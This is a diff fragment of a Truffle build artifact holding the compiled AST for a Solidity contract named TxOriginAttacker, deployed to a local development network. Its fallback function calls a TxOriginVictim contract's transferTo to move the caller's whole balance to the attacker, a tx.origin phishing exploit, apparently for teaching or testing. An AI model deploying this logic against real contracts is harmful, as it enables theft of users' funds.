+                          "type": "address",
+                          "value": "owner"
+                        },
+                        "id": 936,
+                        "name": "Identifier",
+                        "src": "304:5:29"
+                      }
+                    ],
+                    "id": 937,
+                    "name": "Return",
+                    "src": "297:12:29"
+                  }
+                ],
+                "id": 938,
+                "name": "Block",
+                "src": "294:17:29"
+              }
+            ],
+            "id": 939,
+            "name": "FunctionDefinition",
+            "src": "244:67:29"
+          },
+          {
+            "attributes": {
+              "documentation": null,
+              "implemented": true,
+              "isConstructor": false,
+              "kind": "fallback",
+              "modifiers": [
+                null
+              ],
+              "name": "",
+              "scope": 964,
+              "stateMutability": "payable",
+              "superFunction": null,
+              "visibility": "external"
+            },
+            "children": [
+              {
+                "attributes": {
+                  "parameters": [
+                    null
+                  ]
+                },
+                "children": [],
+                "id": 940,
+                "name": "ParameterList",
+                "src": "323:2:29"
+              },
+              {
+                "attributes": {
+                  "parameters": [
+                    null
+                  ]
+                },
+                "children": [],
+                "id": 941,
+                "name": "ParameterList",
+                "src": "344:0:29"
+              },
+              {
+                "children": [
+                  {
+                    "children": [
+                      {
+                        "attributes": {
+                          "argumentTypes": null,
+                          "isConstant": false,
+                          "isLValue": false,
+                          "isPure": false,
+                          "lValueRequested": false,
+                          "operator": "++",
+                          "prefix": false,
+                          "type": "uint256"
+                        },
+                        "children": [
+                          {
+                            "attributes": {
+                              "argumentTypes": null,
+                              "overloadedDeclarations": [
+                                null
+                              ],
+                              "referencedDeclaration": 920,
+                              "type": "uint256",
+                              "value": "count"
+                            },
+                            "id": 942,
+                            "name": "Identifier",
+                            "src": "353:5:29"
+                          }
+                        ],
+                        "id": 943,
+                        "name": "UnaryOperation",
+                        "src": "353:7:29"
+                      }
+                    ],
+                    "id": 944,
+                    "name": "ExpressionStatement",
+                    "src": "353:7:29"
+                  },
+                  {
+                    "attributes": {
+                      "falseBody": null
+                    },
+                    "children": [
+                      {
+                        "attributes": {
+                          "argumentTypes": null,
+                          "commonType": {
+                            "typeIdentifier": "t_uint256",
+                            "typeString": "uint256"
+                          },
+                          "isConstant": false,
+                          "isLValue": false,
+                          "isPure": false,
+                          "lValueRequested": false,
+                          "operator": "<",
+                          "type": "bool"
+                        },
+                        "children": [
+                          {
+                            "attributes": {
+                              "argumentTypes": null,
+                              "overloadedDeclarations": [
+                                null
+                              ],
+                              "referencedDeclaration": 920,
+                              "type": "uint256",
+                              "value": "count"
+                            },
+                            "id": 945,
+                            "name": "Identifier",
+                            "src": "373:5:29"
+                          },
+                          {
+                            "attributes": {
+                              "argumentTypes": null,
+                              "hexvalue": "32",
+                              "isConstant": false,
+                              "isLValue": false,
+                              "isPure": true,
+                              "lValueRequested": false,
+                              "subdenomination": null,
+                              "token": "number",
+                              "type": "int_const 2",
+                              "value": "2"
+                            },
+                            "id": 946,
+                            "name": "Literal",
+                            "src": "381:1:29"
+                          }
+                        ],
+                        "id": 947,
+                        "name": "BinaryOperation",
+                        "src": "373:9:29"
+                      },
+                      {
+                        "children": [
+                          {
+                            "attributes": {
+                              "argumentTypes": null,
+                              "isConstant": false,
+                              "isLValue": false,
+                              "isPure": false,
+                              "isStructConstructorCall": false,
+                              "lValueRequested": false,
+                              "names": [
+                                null
+                              ],
+                              "type": "tuple()",
+                              "type_conversion": false
+                            },
+                            "children": [
+                              {
+                                "attributes": {
+                                  "argumentTypes": [
+                                    {
+                                      "typeIdentifier": "t_uint256",
+                                      "typeString": "uint256"
+                                    },
+                                    {
+                                      "typeIdentifier": "t_address_payable",
+                                      "typeString": "address payable"
+                                    }
+                                  ],
+                                  "isConstant": false,
+                                  "isLValue": false,
+                                  "isPure": false,
+                                  "lValueRequested": false,
+                                  "member_name": "transferTo",
+                                  "referencedDeclaration": 917,
+                                  "type": "function (uint256,address payable) external"
+                                },
+                                "children": [
+                                  {
+                                    "attributes": {
+                                      "argumentTypes": null,
+                                      "isConstant": false,
+                                      "isLValue": false,
+                                      "isPure": false,
+                                      "isStructConstructorCall": false,
+                                      "lValueRequested": false,
+                                      "names": [
+                                        null
+                                      ],
+                                      "type": "contract TxOriginVictim",
+                                      "type_conversion": true
+                                    },
+                                    "children": [
+                                      {
+                                        "attributes": {
+                                          "argumentTypes": [
+                                            {
+                                              "typeIdentifier": "t_address_payable",
+                                              "typeString": "address payable"
+                                            }
+                                          ],
+                                          "overloadedDeclarations": [
+                                            null
+                                          ],
+                                          "referencedDeclaration": 918,
+                                          "type": "type(contract TxOriginVictim)",
+                                          "value": "TxOriginVictim"
+                                        },
+                                        "id": 948,
+                                        "name": "Identifier",
+                                        "src": "395:14:29"
+                                      },
+                                      {
+                                        "attributes": {
+                                          "argumentTypes": null,
+                                          "isConstant": false,
+                                          "isLValue": false,
+                                          "isPure": false,
+                                          "lValueRequested": false,
+                                          "member_name": "sender",
+                                          "referencedDeclaration": null,
+                                          "type": "address payable"
+                                        },
+                                        "children": [
+                                          {
+                                            "attributes": {
+                                              "argumentTypes": null,
+                                              "overloadedDeclarations": [
+                                                null
+                                              ],
+                                              "referencedDeclaration": 1167,
+                                              "type": "msg",
+                                              "value": "msg"
+                                            },
+                                            "id": 949,
+                                            "name": "Identifier",
+                                            "src": "410:3:29"
+                                          }
+                                        ],
+                                        "id": 950,
+                                        "name": "MemberAccess",
+                                        "src": "410:10:29"
+                                      }
+                                    ],
+                                    "id": 951,
+                                    "name": "FunctionCall",
+                                    "src": "395:26:29"
+                                  }
+                                ],
+                                "id": 952,
+                                "name": "MemberAccess",
+                                "src": "395:37:29"
+                              },
+                              {
+                                "attributes": {
+                                  "argumentTypes": null,
+                                  "isConstant": false,
+                                  "isLValue": false,
+                                  "isPure": false,
+                                  "lValueRequested": false,
+                                  "member_name": "balance",
+                                  "referencedDeclaration": null,
+                                  "type": "uint256"
+                                },
+                                "children": [
+                                  {
+                                    "attributes": {
+                                      "argumentTypes": null,
+                                      "isConstant": false,
+                                      "isLValue": false,
+                                      "isPure": false,
+                                      "lValueRequested": false,
+                                      "member_name": "sender",
+                                      "referencedDeclaration": null,
+                                      "type": "address payable"
+                                    },
+                                    "children": [
+                                      {
+                                        "attributes": {
+                                          "argumentTypes": null,
+                                          "overloadedDeclarations": [
+                                            null
+                                          ],
+                                          "referencedDeclaration": 1167,
+                                          "type": "msg",
+                                          "value": "msg"
+                                        },
+                                        "id": 953,
+                                        "name": "Identifier",
+                                        "src": "433:3:29"
+                                      }
+                                    ],
+                                    "id": 954,
+                                    "name": "MemberAccess",
+                                    "src": "433:10:29"
+                                  }
+                                ],
+                                "id": 955,
+                                "name": "MemberAccess",
+                                "src": "433:18:29"
+                              },
+                              {
+                                "attributes": {
+                                  "argumentTypes": null,
+                                  "isConstant": false,
+                                  "isLValue": false,
+                                  "isPure": false,
+                                  "isStructConstructorCall": false,
+                                  "lValueRequested": false,
+                                  "names": [
+                                    null
+                                  ],
+                                  "type": "address payable",
+                                  "type_conversion": true
+                                },
+                                "children": [
+                                  {
+                                    "attributes": {
+                                      "argumentTypes": [
+                                        {
+                                          "typeIdentifier": "t_contract$_TxOriginAttacker_$964",
+                                          "typeString": "contract TxOriginAttacker"
+                                        }
+                                      ],
+                                      "isConstant": false,
+                                      "isLValue": false,
+                                      "isPure": true,
+                                      "lValueRequested": false,
+                                      "type": "type(address)",
+                                      "value": "address"
+                                    },
+                                    "id": 956,
+                                    "name": "ElementaryTypeNameExpression",
+                                    "src": "453:7:29"
+                                  },
+                                  {
+                                    "attributes": {
+                                      "argumentTypes": null,
+                                      "overloadedDeclarations": [
+                                        null
+                                      ],
+                                      "referencedDeclaration": 1249,
+                                      "type": "contract TxOriginAttacker",
+                                      "value": "this"
+                                    },
+                                    "id": 957,
+                                    "name": "Identifier",
+                                    "src": "461:4:29"
+                                  }
+                                ],
+                                "id": 958,
+                                "name": "FunctionCall",
+                                "src": "453:13:29"
+                              }
+                            ],
+                            "id": 959,
+                            "name": "FunctionCall",
+                            "src": "395:72:29"
+                          }
+                        ],
+                        "id": 960,
+                        "name": "ExpressionStatement",
+                        "src": "395:72:29"
+                      }
+                    ],
+                    "id": 961,
+                    "name": "IfStatement",
+                    "src": "369:98:29"
+                  }
+                ],
+                "id": 962,
+                "name": "Block",
+                "src": "344:129:29"
+              }
+            ],
+            "id": 963,
+            "name": "FunctionDefinition",
+            "src": "315:158:29"
+          }
+        ],
+        "id": 964,
+        "name": "ContractDefinition",
+        "src": "123:352:29"
+      }
+    ],
+    "id": 965,
+    "name": "SourceUnit",
+    "src": "0:478:29"
+  },
+  "compiler": {
+    "name": "solc",
+    "version": "0.5.16+commit.9c3226ce.Emscripten.clang"
+  },
+  "networks": {
+    "5777": {
+      "events": {},
+      "links": {},
+      "address": "0xCF24fb6612A79Cfb8F9694886e75f084f9628834",
+      "transactionHash": "0x42de6d6a9ca76bcf805024f347b2bad153639c316c33ef38d1dfc9246d4aea49"
+    }
+  },
+  "schemaVersion": "3.3.4",
+  "updatedAt": "2023-02-07T05:48:47.711Z",
+  "networkType": "ethereum",
+  "devdoc": {
+    "methods": {}
+  },
+  "userdoc": {
+    "methods": {}
+  }
+}
